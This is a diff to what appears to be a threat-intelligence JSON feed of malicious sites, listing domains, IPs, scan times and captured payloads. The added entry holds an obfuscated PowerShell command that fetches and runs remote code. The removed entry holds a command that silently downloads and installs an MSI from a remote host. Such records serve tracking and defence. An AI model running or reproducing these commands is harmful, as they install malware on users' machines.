@@ -1,5 +1,18 @@
 [
   {
+    "UrlDomain": "blog.asiaticketsbooking.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "103.153.68.243"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxs0g9bt05bn0omll82hojcw",
+    "ScannedAt": "2026-12-17T20:27:18.489000+00:00"
+  },
+  {
     "UrlDomain": "kebabbey.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -2487,25 +2500,5 @@
     ],
     "ReportId": "cmxpc4xbr00090oml3n5l5kpw",
     "ScannedAt": "2026-12-15T23:31:06.581000+00:00"
-  },
-  {
-    "UrlDomain": "mashanova.com",
-    "DeliveryUrl": [
-      "ter.megerebete.click",
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "160.153.0.32"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxp6olul18450omllxe23ryb",
-    "ScannedAt": "2026-12-15T20:58:27.142000+00:00"
   }
 ]
